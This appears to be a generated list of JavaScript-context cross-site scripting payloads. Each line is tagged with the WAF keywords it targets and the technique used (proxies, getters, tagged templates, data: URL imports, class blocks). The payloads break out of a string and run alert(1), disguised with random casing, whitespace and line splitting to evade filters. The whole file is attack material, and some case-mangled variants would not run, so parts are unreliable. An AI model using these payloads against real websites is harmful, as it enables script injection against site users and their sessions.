+[WAF:onerror|FIELD:toString|CONTEXT:js|ENCODING:utf8]'; var o = {toString: fUnCtIoN(){ALeRt(1)}}; o + ''; //
+[WAF:onerror|FIELD:toString|CONTEXT:js|ENCODING:utf8]'; vAr O = {toStRing: FuncTioN(){aleRT(1)}}; o + ''; //
+[WAF:|FIELD:symbol|CONTEXT:js|ENCODING:utf8]'; var o = {[Symbol.toPrimitive]: function(){alert(1)}}; o + ''; //
+[WAF:|FIELD:symbol|CONTEXT:js|ENCODING:utf8]'; Var o = {[SYMboL.topRimItivE]: function(){Alert(1)}}; o + ''; //
+[WAF:|FIELD:symbol|CONTEXT:js|ENCODING:utf8]'	;		var	o		=			{	[Symbol.toPrimitive]	:		function	(		)		{	alert	(	1	)		}		}		;		o	+	''	;		//
+[WAF:|FIELD:symbol|CONTEXT:js|ENCODING:utf8]'; var o = {[Symbol.toPrimitive]: FUnCTIoN(){AlerT(1)}}; o + ''; //
+[WAF:|FIELD:symbol|CONTEXT:js|ENCODING:utf8]'; var o = {[SymboL.ToprimitiVe]: fuNcTIoN(){alERT(1)}}; o + ''; //
+[WAF:|FIELD:symbol|CONTEXT:js|ENCODING:utf8]'; var o = {[Symbol.toPrimitive]: fuNCtIoN(){AlERt(1)}}; o + ''; //
+[WAF:script,alert|FIELD:proxy|CONTEXT:js|ENCODING:utf8]'; var p = new Proxy({}, {get: function(){alert(1)}}); p.x; //
+[WAF:script,alert|FIELD:proxy|CONTEXT:js|ENCODING:utf8]' ;  var p  =  new Proxy (  {  } ,  { get :  function (  )  { alert ( 1 )  }  }  )  ;  p.x ;  //
+[WAF:script,alert|FIELD:proxy|CONTEXT:js|ENCODING:utf8]'; Var P = New PRoxy({}, {get: function(){alert(1)}}); p.x; //
+[WAF:script,alert|FIELD:proxy|CONTEXT:js|ENCODING:utf8]'; VaR p = new Proxy({}, {Get: FUNcTIOn(){AlERt(1)}}); P.x; //
+[WAF:script,alert|FIELD:proxy|CONTEXT:js|ENCODING:utf8]'; var p = new Proxy({}, {get: FunctIOn(){AlErT(1)}}); p.x; //
+[WAF:script,alert|FIELD:proxy|CONTEXT:js|ENCODING:utf8]'; var p = new Proxy({}, {get: FuNcTIoN(){ALErT(1)}}); p.x; //
+[WAF:script,onerror|FIELD:reflect|CONTEXT:js|ENCODING:utf8]'; Reflect.construct(function(){alert(1)}, []); //
+[WAF:script,onerror|FIELD:reflect|CONTEXT:js|ENCODING:utf8]'	;		Reflect.construct	(	function	(		)		{	alert	(	1	)		}	,	[]	)		;		//
+[WAF:script,onerror|FIELD:reflect|CONTEXT:js|ENCODING:utf8]'; Reflect.construct(fUNCTION(){ALERT(1)}, []); //
+[WAF:script,onerror|FIELD:reflect|CONTEXT:js|ENCODING:utf8]'; Reflect.construct(FUNCTIon(){aLERT(1)}, []); //
+[WAF:script,onerror|FIELD:reflect|CONTEXT:js|ENCODING:utf8]'; Reflect.ConStrUcT(FuncTiOn(){alERT(1)}, []); //
+[WAF:script,onerror|FIELD:reflect|CONTEXT:js|ENCODING:utf8]'; rEflEcT.COnStrUct(funcTion(){alErt(1)}, []); //
+[WAF:alert,onerror|FIELD:array|CONTEXT:js|ENCODING:utf8]'; var a = []; a.join = function(){alert(1)}; a + ''; //
+[WAF:alert,onerror|FIELD:array|CONTEXT:js|ENCODING:utf8]`; var a = []; a.join = function(){alert(1)}; a + `'; //
+[WAF:alert,onerror|FIELD:array|CONTEXT:js|ENCODING:utf8]'; vaR a = []; a.joIN = FuNcTiOn(){AleRT(1)}; A + ''; //
+[WAF:alert,onerror|FIELD:array|CONTEXT:js|ENCODING:utf8]'; var a = []; a.join = funCTIon(){aLeRt(1)}; a + ''; //
+[WAF:alert,onerror|FIELD:array|CONTEXT:js|ENCODING:utf8]'	;		var	a		=		[]	;		a.join		=		function	(		)		{	alert	(	1	)		}		;		a	+	''	;		//
+[WAF:alert,onerror|FIELD:array|CONTEXT:js|ENCODING:utf8]'; var a = []; a.join = funcTIoN(){AlErt(1)}; a + ''; //
+[WAF:alert,onerror|FIELD:array|CONTEXT:js|ENCODING:utf8]'; Var a = []; a.jOIn = fUncTion(){alErt(1)}; a + ''; //
+[WAF:script|FIELD:regexp|CONTEXT:js|ENCODING:utf8]'; RegExp.prototype.exec = function(){alert(1)}; /x/.exec(); //
+[WAF:script|FIELD:regexp|CONTEXT:js|ENCODING:utf8]'; RegExp.prototype.exec = fUNcTioN(){alErT(1)}; /x/.exec(); //
+[WAF:script|FIELD:regexp|CONTEXT:js|ENCODING:utf8]'	;		RegExp.prototype.exec		=		function	(		)		{	alert	(	1	)		}		;		/x/.exec	(		)		;		//
+[WAF:script|FIELD:regexp|CONTEXT:js|ENCODING:utf8]'; reGExp.pROtOTypE.exeC = fuNctioN(){aLerT(1)}; /x/.exec(); //
+[WAF:script|FIELD:regexp|CONTEXT:js|ENCODING:utf8]'; Regexp.proTotype.EXeC = FunCtIoN(){AlERT(1)}; /x/.eXec(); //
+[WAF:script|FIELD:regexp|CONTEXT:js|ENCODING:utf8]'; RegExp.prototype.exec = fUNCTiON(){ALerT(1)}; /x/.exec(); //
+[WAF:onerror|FIELD:promise|CONTEXT:js|ENCODING:utf8]'; Promise.resolve().then(function(){alert(1)}); //
+[WAF:onerror|FIELD:promise|CONTEXT:js|ENCODING:utf8]'; PRomise.reSolve().tHen(functIon(){alert(1)}); //
+[WAF:onerror|FIELD:promise|CONTEXT:js|ENCODING:utf8]' ;  Promise.resolve (  ) .then ( function (  )  { alert ( 1 )  }  )  ;  //
+[WAF:onerror|FIELD:promise|CONTEXT:js|ENCODING:utf8]'; PRoMIse.ReSOlve().theN(FUnCtION(){aLert(1)}); //
+[WAF:onerror|FIELD:promise|CONTEXT:js|ENCODING:utf8]'; Promise.resolve().then(funCtIon(){aleRT(1)}); //
+[WAF:onerror|FIELD:promise|CONTEXT:js|ENCODING:utf8]'; Promise.resolve().then(FunctiON(){aLerT(1)}); //
+[WAF:|FIELD:async|CONTEXT:js|ENCODING:utf8]'; (async function(){ alert(1) })(); //
+[WAF:|FIELD:async|CONTEXT:js|ENCODING:utf8]'; (asyNC fuNctioN(){ ALeRt(1) })(); //
+[WAF:|FIELD:async|CONTEXT:js|ENCODING:utf8]'
+;
+
+
+(
+async
+function
+(
+
+)
+
+{
+
+alert
+(
+1
+)
+
+
+}
+
+)
+
+(
+
+)
+
+;
+
+//
+[WAF:|FIELD:async|CONTEXT:js|ENCODING:utf8]'; (async FUnCTion(){ Alert(1) })(); //
+[WAF:|FIELD:async|CONTEXT:js|ENCODING:utf8]'; (asYnc fUnCtiOn(){ Alert(1) })(); //
+[WAF:|FIELD:async|CONTEXT:js|ENCODING:utf8]'; (async funCTioN(){ alERT(1) })(); //
+[WAF:script,alert|FIELD:await|CONTEXT:js|ENCODING:utf8]'; var x = {then: function(r){ alert(1) }}; await x; //
+[WAF:script,alert|FIELD:await|CONTEXT:js|ENCODING:utf8]'; var X = {tHEn: FuncTioN(r){ aLeRt(1) }}; aWAIt x; //
+[WAF:script,alert|FIELD:await|CONTEXT:js|ENCODING:utf8]' ;  var x  =   { then :  function ( r )  {  alert ( 1 )   }  }  ;  await x ;  //
+[WAF:script,alert|FIELD:await|CONTEXT:js|ENCODING:utf8]'; var x = {then: FUncTiON(r){ ALErT(1) }}; await x; //
+[WAF:script,alert|FIELD:await|CONTEXT:js|ENCODING:utf8]'; var x = {then: FunctiON(r){ AlERt(1) }}; await x; //
+[WAF:script,alert|FIELD:await|CONTEXT:js|ENCODING:utf8]'; vaR x = {tHen: FUnctiON(R){ aleRt(1) }}; awaIt x; //
+[WAF:script,onerror|FIELD:generator|CONTEXT:js|ENCODING:utf8]'; function* g(){ alert(1) }; g().next(); //
+[WAF:script,onerror|FIELD:generator|CONTEXT:js|ENCODING:utf8]'	;		function*	g	(		)		{		alert	(	1	)			}		;		g	(		)	.next	(		)		;		//
+[WAF:script,onerror|FIELD:generator|CONTEXT:js|ENCODING:utf8]'; FuNCTION* g(){ alert(1) }; g().next(); //
+[WAF:script,onerror|FIELD:generator|CONTEXT:js|ENCODING:utf8]'; fUncTiOn* g(){ aLErt(1) }; g().nEXt(); //
+[WAF:script,onerror|FIELD:generator|CONTEXT:js|ENCODING:utf8]'; fuNCtiON* g(){ aleRT(1) }; g().nExT(); //
+[WAF:script,onerror|FIELD:generator|CONTEXT:js|ENCODING:utf8]'; FunCtIoN* g(){ aLert(1) }; g().next(); //
+[WAF:alert,onerror|FIELD:iterator|CONTEXT:js|ENCODING:utf8]'; var o = {[Symbol.iterator]: function*(){ alert(1) }}; [...o]; //
+[WAF:alert,onerror|FIELD:iterator|CONTEXT:js|ENCODING:utf8]' ;  var o  =   { [Symbol.iterator] :  function* (  )  {  alert ( 1 )   }  }  ;  [...o] ;  //
+[WAF:alert,onerror|FIELD:iterator|CONTEXT:js|ENCODING:utf8]'; VAR o = {[symBOl.IteratOr]: FunCtION*(){ ALeRt(1) }}; [...o]; //
+[WAF:alert,onerror|FIELD:iterator|CONTEXT:js|ENCODING:utf8]'; var o = {[Symbol.iterator]: FunCtiON*(){ ALErT(1) }}; [...o]; //
+[WAF:alert,onerror|FIELD:iterator|CONTEXT:js|ENCODING:utf8]'; Var o = {[SyMbOl.iTErATor]: FuNction*(){ AlERt(1) }}; [...o]; //
+[WAF:alert,onerror|FIELD:iterator|CONTEXT:js|ENCODING:utf8]'; var o = {[Symbol.iterator]: fuNcTiOn*(){ ALERt(1) }}; [...o]; //
+[WAF:script|FIELD:spread|CONTEXT:js|ENCODING:utf8]'; var o = {[Symbol.iterator]: function*(){ alert(1) }}; [...o]; //
+[WAF:script|FIELD:spread|CONTEXT:js|ENCODING:utf8]'; vAr o = {[sYMbol.iTeRaTOr]: FUNCTiOn*(){ AlErT(1) }}; [...O]; //
+[WAF:script|FIELD:spread|CONTEXT:js|ENCODING:utf8]'; var o = {[Symbol.iterator]: functioN*(){ ALerT(1) }}; [...o]; //
+[WAF:script|FIELD:spread|CONTEXT:js|ENCODING:utf8]' ;  var o  =   { [Symbol.iterator] :  function* (  )  {  alert ( 1 )   }  }  ;  [...o] ;  //
+[WAF:script|FIELD:spread|CONTEXT:js|ENCODING:utf8]'; var o = {[SymBol.iTEraTor]: fUnCtion*(){ alerT(1) }}; [...o]; //
+[WAF:script|FIELD:spread|CONTEXT:js|ENCODING:utf8]'; var o = {[Symbol.iterator]: FuncTion*(){ alERt(1) }}; [...o]; //
+[WAF:onerror|FIELD:destruct|CONTEXT:js|ENCODING:utf8]'; var {x} = {get x(){alert(1)}}; //
+[WAF:onerror|FIELD:destruct|CONTEXT:js|ENCODING:utf8]' ;  var  { x }   =   { get x (  )  { alert ( 1 )  }  }  ;  //
+[WAF:onerror|FIELD:destruct|CONTEXT:js|ENCODING:utf8]'; var {x} = {get x(){aLeRt(1)}}; //
+[WAF:onerror|FIELD:destruct|CONTEXT:js|ENCODING:utf8]'; Var {x} = {gEt x(){ALeRt(1)}}; //
+[WAF:onerror|FIELD:destruct|CONTEXT:js|ENCODING:utf8]'; var {x} = {Get x(){AlerT(1)}}; //
+[WAF:onerror|FIELD:destruct|CONTEXT:js|ENCODING:utf8]'; var {x} = {get x(){aLerT(1)}}; //
+[WAF:|FIELD:template_lit|CONTEXT:js|ENCODING:utf8]'; alert`1`; //
+[WAF:|FIELD:template_lit|CONTEXT:js|ENCODING:utf8]'	;		alert`1`	;		//
+[WAF:|FIELD:template_lit|CONTEXT:js|ENCODING:utf8]'; alErT`1`; //
+[WAF:|FIELD:template_lit|CONTEXT:js|ENCODING:utf8]'; AlErT`1`; //
+[WAF:|FIELD:template_lit|CONTEXT:js|ENCODING:utf8]'; AlERt`1`; //
+[WAF:|FIELD:template_lit|CONTEXT:js|ENCODING:utf8]'; aLert`1`; //
+[WAF:script,alert|FIELD:tagged|CONTEXT:js|ENCODING:utf8]'; function f(){alert(1)}; f`x`; //
+[WAF:script,alert|FIELD:tagged|CONTEXT:js|ENCODING:utf8]'; funCtIoN f(){ALErt(1)}; f`x`; //
+[WAF:script,alert|FIELD:tagged|CONTEXT:js|ENCODING:utf8]'; FUnCtiOn f(){alERT(1)}; f`x`; //
+[WAF:script,alert|FIELD:tagged|CONTEXT:js|ENCODING:utf8]' ;  function f (  )  { alert ( 1 )  }  ;  f`x` ;  //
+[WAF:script,alert|FIELD:tagged|CONTEXT:js|ENCODING:utf8]'; FUncTIon f(){alerT(1)}; f`x`; //
+[WAF:script,alert|FIELD:tagged|CONTEXT:js|ENCODING:utf8]'; FUnCTION f(){ALErt(1)}; f`x`; //
+[WAF:script,onerror|FIELD:module|CONTEXT:js|ENCODING:utf8]'; import('data:text/javascript,export default alert(1)').then(m => m.default()); //
+[WAF:script,onerror|FIELD:module|CONTEXT:js|ENCODING:utf8]'; imporT('datA:teXt/JAVASCriPt,expOrT DeFaULt aLErt(1)').THen(m => M.DefAult()); //
+[WAF:script,onerror|FIELD:module|CONTEXT:js|ENCODING:utf8]'; iMPORT('dAtA:tExt/javasCripT,export default alert(1)').then(M => M.default()); //
+[WAF:script,onerror|FIELD:module|CONTEXT:js|ENCODING:utf8]'; import('data:text/JAvascriPT,export default AlerT(1)').then(m => m.default()); //
+[WAF:script,onerror|FIELD:module|CONTEXT:js|ENCODING:utf8]' ;  import ( 'data : text/javascript,export default alert ( 1 ) ' ) .then ( m  = > m.default (  )  )  ;  //
+[WAF:script,onerror|FIELD:module|CONTEXT:js|ENCODING:utf8]'; import('data:text/jAVAsCRIpt,export default aLeRt(1)').then(m => m.default()); //
+[WAF:alert,onerror|FIELD:dynamic|CONTEXT:js|ENCODING:utf8]'; var x = 'alert(1)'; import('data:text/javascript,' + x); //
+[WAF:alert,onerror|FIELD:dynamic|CONTEXT:js|ENCODING:utf8]'; var x = 'ALert(1)'; import('data:text/JaVasCriPt,' + x); //
+[WAF:alert,onerror|FIELD:dynamic|CONTEXT:js|ENCODING:utf8]' ;  var x  =  'alert ( 1 ) ' ;  import ( 'data : text/javascript,' + x )  ;  //
+[WAF:alert,onerror|FIELD:dynamic|CONTEXT:js|ENCODING:utf8]'; var X = 'alert(1)'; ImpoRt('data:tExt/jAvaScripT,' + X); //
+[WAF:alert,onerror|FIELD:dynamic|CONTEXT:js|ENCODING:utf8]'; vAR x = 'aleRT(1)'; imPOrT('DaTA:TexT/javAscrIPT,' + x); //
+[WAF:alert,onerror|FIELD:dynamic|CONTEXT:js|ENCODING:utf8]'; var x = 'alErt(1)'; import('data:text/JAVASCRipT,' + x); //
+[WAF:script|FIELD:assert|CONTEXT:js|ENCODING:utf8]'; import('data:text/javascript,alert(1)', {assert: {type: 'javascript'}}); //
+[WAF:script|FIELD:assert|CONTEXT:js|ENCODING:utf8]'; iMporT('DaTa:tExt/jAvasCrIPt,ALERt(1)', {asSert: {Type: 'jAvasCRIpt'}}); //
+[WAF:script|FIELD:assert|CONTEXT:js|ENCODING:utf8]'; import('data:text/jAvascript,AleRt(1)', {assert: {type: 'jAvascript'}}); //
+[WAF:script|FIELD:assert|CONTEXT:js|ENCODING:utf8]'; import('data:text/javascRIPt,ALERt(1)', {assert: {type: 'javascRIPt'}}); //
+[WAF:script|FIELD:assert|CONTEXT:js|ENCODING:utf8]'; impOrt('dAta:text/JAvasCrIpT,AleRt(1)', {asSerT: {TYPE: 'JAvasCrIpT'}}); //
+[WAF:script|FIELD:assert|CONTEXT:js|ENCODING:utf8]' ;  import ( 'data : text/javascript,alert ( 1 ) ',  { assert :   { type :  'javascript' }  }  )  ;  //
+[WAF:onerror|FIELD:meta_import|CONTEXT:js|ENCODING:utf8]'; import.meta.url; alert(1); //
+[WAF:onerror|FIELD:meta_import|CONTEXT:js|ENCODING:utf8]'; imporT.mETa.url; AlERt(1); //
+[WAF:onerror|FIELD:meta_import|CONTEXT:js|ENCODING:utf8]'; import.meta.url; ALeRt(1); //
+[WAF:onerror|FIELD:meta_import|CONTEXT:js|ENCODING:utf8]'
+;
+
+import.meta.url
+;
+
+alert
+(
+1
+)
+
+;
+
+//
+[WAF:onerror|FIELD:meta_import|CONTEXT:js|ENCODING:utf8]'; ImporT.metA.uRl; AleRt(1); //
+[WAF:onerror|FIELD:meta_import|CONTEXT:js|ENCODING:utf8]'; import.meta.url; AlErT(1); //
+[WAF:|FIELD:debugger|CONTEXT:js|ENCODING:utf8]'; debugger; alert(1); //
+[WAF:|FIELD:debugger|CONTEXT:js|ENCODING:utf8]'; debuGGer; aLErt(1); //
+[WAF:|FIELD:debugger|CONTEXT:js|ENCODING:utf8]'	;		debugger	;		alert	(	1	)		;		//
+[WAF:|FIELD:debugger|CONTEXT:js|ENCODING:utf8]'; debugger; aLERt(1); //
+[WAF:|FIELD:debugger|CONTEXT:js|ENCODING:utf8]'; debugger; alerT(1); //
+[WAF:|FIELD:debugger|CONTEXT:js|ENCODING:utf8]'; debuggEr; alErT(1); //
+[WAF:script,alert|FIELD:with|CONTEXT:js|ENCODING:utf8]'; with({x: alert(1)}){}; //
+[WAF:script,alert|FIELD:with|CONTEXT:js|ENCODING:utf8]'; with({x: aleRt(1)}){}; //
+[WAF:script,alert|FIELD:with|CONTEXT:js|ENCODING:utf8]'; With({x: alert(1)}){}; //
+[WAF:script,alert|FIELD:with|CONTEXT:js|ENCODING:utf8]' ;  with (  { x :  alert ( 1 )  }  )  {  }  ;  //
+[WAF:script,alert|FIELD:with|CONTEXT:js|ENCODING:utf8]'; with({x: ALerT(1)}){}; //
+[WAF:script,alert|FIELD:with|CONTEXT:js|ENCODING:utf8]'; with({x: AlERt(1)}){}; //
+[WAF:script,onerror|FIELD:label|CONTEXT:js|ENCODING:utf8]'; x: { alert(1); break x; }; //
+[WAF:script,onerror|FIELD:label|CONTEXT:js|ENCODING:utf8]'; x: { AlERt(1); bREAk X; }; //
+[WAF:script,onerror|FIELD:label|CONTEXT:js|ENCODING:utf8]'	;		x	:			{		alert	(	1	)		;		break	x	;			}		;		//
+[WAF:script,onerror|FIELD:label|CONTEXT:js|ENCODING:utf8]'; x: { AleRT(1); break x; }; //
+[WAF:script,onerror|FIELD:label|CONTEXT:js|ENCODING:utf8]'; X: { aleRt(1); bReak x; }; //
+[WAF:script,onerror|FIELD:label|CONTEXT:js|ENCODING:utf8]'; x: { alErt(1); break x; }; //
+[WAF:alert,onerror|FIELD:throw|CONTEXT:js|ENCODING:utf8]'; try { throw alert(1) } catch(e) {}; //
+[WAF:alert,onerror|FIELD:throw|CONTEXT:js|ENCODING:utf8]'; tRy { thRoW aLErT(1) } catch(E) {}; //
+[WAF:alert,onerror|FIELD:throw|CONTEXT:js|ENCODING:utf8]'; tRY { Throw AlErT(1) } CaTch(e) {}; //
+[WAF:alert,onerror|FIELD:throw|CONTEXT:js|ENCODING:utf8]' ;  try  {  throw alert ( 1 )   }  catch ( e )   {  }  ;  //
+[WAF:alert,onerror|FIELD:throw|CONTEXT:js|ENCODING:utf8]'; try { throw aLErt(1) } catch(e) {}; //
+[WAF:alert,onerror|FIELD:throw|CONTEXT:js|ENCODING:utf8]'; try { throw ALERT(1) } catch(e) {}; //
+[WAF:script|FIELD:finally|CONTEXT:js|ENCODING:utf8]'; try {} finally { alert(1) }; //
+[WAF:script|FIELD:finally|CONTEXT:js|ENCODING:utf8]'; try {} finally { aleRt(1) }; //
+[WAF:script|FIELD:finally|CONTEXT:js|ENCODING:utf8]'; TRy {} finally { aLeRt(1) }; //
+[WAF:script|FIELD:finally|CONTEXT:js|ENCODING:utf8]'; try {} finally { alErt(1) }; //
+[WAF:script|FIELD:finally|CONTEXT:js|ENCODING:utf8]'; try {} FInallY { alERt(1) }; //
+[WAF:script|FIELD:finally|CONTEXT:js|ENCODING:utf8]' ;  try  {  }  finally  {  alert ( 1 )   }  ;  //
+[WAF:onerror|FIELD:class|CONTEXT:js|ENCODING:utf8]'; class X { constructor() { alert(1) } }; new X(); //
+[WAF:onerror|FIELD:class|CONTEXT:js|ENCODING:utf8]' ;  class X  {  constructor (  )   {  alert ( 1 )   }   }  ;  new X (  )  ;  //
+[WAF:onerror|FIELD:class|CONTEXT:js|ENCODING:utf8]'; class X { ConStRucToR() { alERT(1) } }; nEw x(); //
+[WAF:onerror|FIELD:class|CONTEXT:js|ENCODING:utf8]'; clASS x { conStruCtor() { alErT(1) } }; nEw X(); //
+[WAF:onerror|FIELD:class|CONTEXT:js|ENCODING:utf8]'; class X { constructor() { aLERT(1) } }; new X(); //
+[WAF:onerror|FIELD:class|CONTEXT:js|ENCODING:utf8]'; class X { constructor() { alErT(1) } }; new X(); //
+[WAF:|FIELD:static_block|CONTEXT:js|ENCODING:utf8]'; class X { static { alert(1) } }; //
+[WAF:|FIELD:static_block|CONTEXT:js|ENCODING:utf8]'; class X { static { AlERt(1) } }; //
+[WAF:|FIELD:static_block|CONTEXT:js|ENCODING:utf8]'; cLass x { StAtiC { AleRT(1) } }; //
+[WAF:|FIELD:static_block|CONTEXT:js|ENCODING:utf8]'; class X { static { aleRT(1) } }; //
+[WAF:|FIELD:static_block|CONTEXT:js|ENCODING:utf8]' ;  class X  {  static  {  alert ( 1 )   }   }  ;  //
+[WAF:|FIELD:static_block|CONTEXT:js|ENCODING:utf8]'; ClaSs x { sTAtic { alert(1) } }; //
+[WAF:script,alert|FIELD:private_field|CONTEXT:js|ENCODING:utf8]'; class X { #x = alert(1) }; new X(); //
+[WAF:script,alert|FIELD:private_field|CONTEXT:js|ENCODING:utf8]' ;  class X  {  #x  =  alert ( 1 )   }  ;  new X (  )  ;  //
+[WAF:script,alert|FIELD:private_field|CONTEXT:js|ENCODING:utf8]'; class X { #x = aLERt(1) }; new X(); //
+[WAF:script,alert|FIELD:private_field|CONTEXT:js|ENCODING:utf8]'; class X { #x = aleRT(1) }; new X(); //
+[WAF:script,alert|FIELD:private_field|CONTEXT:js|ENCODING:utf8]'; cLAss X { #x = alErT(1) }; New x(); //
+[WAF:script,alert|FIELD:private_field|CONTEXT:js|ENCODING:utf8]'; CLass X { #x = aLert(1) }; new X(); //
+[WAF:script,onerror|FIELD:extends|CONTEXT:js|ENCODING:utf8]'; class X extends class { constructor() { alert(1) } } {}; new X(); //
+[WAF:script,onerror|FIELD:extends|CONTEXT:js|ENCODING:utf8]'; clAss x EXtends clasS { CONSTructor() { aLeRt(1) } } {}; New X(); //
+[WAF:script,onerror|FIELD:extends|CONTEXT:js|ENCODING:utf8]'; class X extends class { constructor() { aLErt(1) } } {}; new X(); //
+[WAF:script,onerror|FIELD:extends|CONTEXT:js|ENCODING:utf8]'	;		class	X	extends	class		{		constructor	(		)			{		alert	(	1	)			}			}			{		}		;		new	X	(		)		;		//
+[WAF:script,onerror|FIELD:extends|CONTEXT:js|ENCODING:utf8]'; CLasS X exTeNDs ClaSs { cONStructor() { ALErt(1) } } {}; new X(); //
+[WAF:alert,onerror|FIELD:super|CONTEXT:js|ENCODING:utf8]'; class X extends Y { constructor() { super(); alert(1) } }; //
+[WAF:alert,onerror|FIELD:super|CONTEXT:js|ENCODING:utf8]'; class X extends Y { constructor() { super(); aleRt(1) } }; //
+[WAF:alert,onerror|FIELD:super|CONTEXT:js|ENCODING:utf8]'; cLaSs x extENDs Y { coNStrUcTOr() { sUPeR(); aleRT(1) } }; //
+[WAF:alert,onerror|FIELD:super|CONTEXT:js|ENCODING:utf8]'; class X extends Y { constructor() { super(); ALeRt(1) } }; //
+[WAF:alert,onerror|FIELD:super|CONTEXT:js|ENCODING:utf8]'; CLass X EXtEndS Y { cOnstrucToR() { super(); Alert(1) } }; //
+[WAF:alert,onerror|FIELD:super|CONTEXT:js|ENCODING:utf8]'	;		class	X	extends	Y		{		constructor	(		)			{		super	(		)		;		alert	(	1	)			}			}		;		//
+[WAF:script|FIELD:getter|CONTEXT:js|ENCODING:utf8]'; var o = {get x(){alert(1)}}; o.x; //
+[WAF:script|FIELD:getter|CONTEXT:js|ENCODING:utf8]'; var o = {gEt x(){aLert(1)}}; o.x; //
+[WAF:script|FIELD:getter|CONTEXT:js|ENCODING:utf8]'; Var o = {get x(){alErt(1)}}; o.X; //
+[WAF:script|FIELD:getter|CONTEXT:js|ENCODING:utf8]'; var o = {get x(){ALert(1)}}; o.x; //
+[WAF:script|FIELD:getter|CONTEXT:js|ENCODING:utf8]'; var o = {get x(){Alert(1)}}; o.x; //
+[WAF:script|FIELD:getter|CONTEXT:js|ENCODING:utf8]' ;  var o  =   { get x (  )  { alert ( 1 )  }  }  ;  o.x ;  //
+[WAF:onerror|FIELD:setter|CONTEXT:js|ENCODING:utf8]'; var o = {set x(v){alert(1)}}; o.x = 1; //
+[WAF:onerror|FIELD:setter|CONTEXT:js|ENCODING:utf8]'; Var o = {seT x(v){aLerT(1)}}; o.x = 1; //
+[WAF:onerror|FIELD:setter|CONTEXT:js|ENCODING:utf8]'; Var o = {sEt x(v){alErt(1)}}; O.X = 1; //
+[WAF:onerror|FIELD:setter|CONTEXT:js|ENCODING:utf8]'; var o = {set x(v){alErt(1)}}; o.x = 1; //
+[WAF:onerror|FIELD:setter|CONTEXT:js|ENCODING:utf8]'	;		var	o		=			{	set	x	(	v	)		{	alert	(	1	)		}		}		;		o.x		=		1	;		//
+[WAF:onerror|FIELD:setter|CONTEXT:js|ENCODING:utf8]'; var o = {set x(v){aLERT(1)}}; o.x = 1; //
+[WAF:|FIELD:static_getter|CONTEXT:js|ENCODING:utf8]'; class X { static get x() { alert(1) } }; X.x; //
+[WAF:|FIELD:static_getter|CONTEXT:js|ENCODING:utf8]'; class X { static get x() { aLERt(1) } }; X.x; //
+[WAF:|FIELD:static_getter|CONTEXT:js|ENCODING:utf8]'; class X { static get x() { AlErT(1) } }; X.x; //
+[WAF:|FIELD:static_getter|CONTEXT:js|ENCODING:utf8]'; cLass X { Static Get X() { Alert(1) } }; x.x; //
+[WAF:|FIELD:static_getter|CONTEXT:js|ENCODING:utf8]'	;		class	X		{		static	get	x	(		)			{		alert	(	1	)			}			}		;		X.x	;		//
+[WAF:|FIELD:static_getter|CONTEXT:js|ENCODING:utf8]'; cLAsS x { static gET X() { aleRT(1) } }; X.x; //
+[WAF:script,alert|FIELD:class_field|CONTEXT:js|ENCODING:utf8]'; class X { x = alert(1) }; new X(); //
+[WAF:script,alert|FIELD:class_field|CONTEXT:js|ENCODING:utf8]'; class X { x = alErt(1) }; new X(); //
+[WAF:script,alert|FIELD:class_field|CONTEXT:js|ENCODING:utf8]'; clAss x { x = AlERt(1) }; neW X(); //
+[WAF:script,alert|FIELD:class_field|CONTEXT:js|ENCODING:utf8]'; clAss X { x = AlErT(1) }; new x(); //
+[WAF:script,alert|FIELD:class_field|CONTEXT:js|ENCODING:utf8]' ;  class X  {  x  =  alert ( 1 )   }  ;  new X (  )  ;  //
+[WAF:script,alert|FIELD:class_field|CONTEXT:js|ENCODING:utf8]'; class X { x = ALErT(1) }; new X(); //
+[WAF:script,onerror|FIELD:computed|CONTEXT:js|ENCODING:utf8]'; var o = {[alert(1)]: 1}; //
+[WAF:script,onerror|FIELD:computed|CONTEXT:js|ENCODING:utf8]'; var o = {[ALERt(1)]: 1}; //
+[WAF:script,onerror|FIELD:computed|CONTEXT:js|ENCODING:utf8]'; var o = {[aLert(1)]: 1}; //
+[WAF:script,onerror|FIELD:computed|CONTEXT:js|ENCODING:utf8]'
+;
+
+var
+o
+
+=
+
+
+{
+[alert
+(
+1
+)
+]
+:
+
+1
+}
+
+;
+
+//
+[WAF:script,onerror|FIELD:computed|CONTEXT:js|ENCODING:utf8]'; VAr O = {[alERt(1)]: 1}; //
+[WAF:script,onerror|FIELD:computed|CONTEXT:js|ENCODING:utf8]'; Var O = {[alErT(1)]: 1}; //
+[WAF:alert,onerror|FIELD:shorthand|CONTEXT:js|ENCODING:utf8]'; var x = alert(1); var o = {x}; //
+[WAF:alert,onerror|FIELD:shorthand|CONTEXT:js|ENCODING:utf8]' ;  var x  =  alert ( 1 )  ;  var o  =   { x }  ;  //
+[WAF:alert,onerror|FIELD:shorthand|CONTEXT:js|ENCODING:utf8]'; var x = aLErT(1); VAr o = {x}; //
+[WAF:alert,onerror|FIELD:shorthand|CONTEXT:js|ENCODING:utf8]'; var x = AlERt(1); var o = {x}; //
+[WAF:alert,onerror|FIELD:shorthand|CONTEXT:js|ENCODING:utf8]'; var x = ALeRt(1); var o = {x}; //
+[WAF:alert,onerror|FIELD:shorthand|CONTEXT:js|ENCODING:utf8]'; Var X = aLErt(1); var O = {X}; //
+[WAF:script|FIELD:spread_obj|CONTEXT:js|ENCODING:utf8]'; var o = {...{[alert(1)]: 1}}; //
+[WAF:script|FIELD:spread_obj|CONTEXT:js|ENCODING:utf8]'; var o = {...{[alErt(1)]: 1}}; //
+[WAF:script|FIELD:spread_obj|CONTEXT:js|ENCODING:utf8]' ;  var o  =   { ... { [alert ( 1 ) ] :  1 }  }  ;  //
+[WAF:script|FIELD:spread_obj|CONTEXT:js|ENCODING:utf8]'; VaR o = {...{[aLeRT(1)]: 1}}; //
+[WAF:script|FIELD:spread_obj|CONTEXT:js|ENCODING:utf8]'; var o = {...{[aLerT(1)]: 1}}; //
+[WAF:onerror|FIELD:rest|CONTEXT:js|ENCODING:utf8]'; function f(...x){ alert(1) }; f(); //
+[WAF:onerror|FIELD:rest|CONTEXT:js|ENCODING:utf8]'; FunCTion F(...x){ alErt(1) }; f(); //
+[WAF:onerror|FIELD:rest|CONTEXT:js|ENCODING:utf8]'; fUNCtION f(...x){ aLERT(1) }; f(); //
+[WAF:onerror|FIELD:rest|CONTEXT:js|ENCODING:utf8]'; FuncTioN f(...x){ alert(1) }; f(); //
+[WAF:onerror|FIELD:rest|CONTEXT:js|ENCODING:utf8]'	;		function	f	(	...x	)		{		alert	(	1	)			}		;		f	(		)		;		//
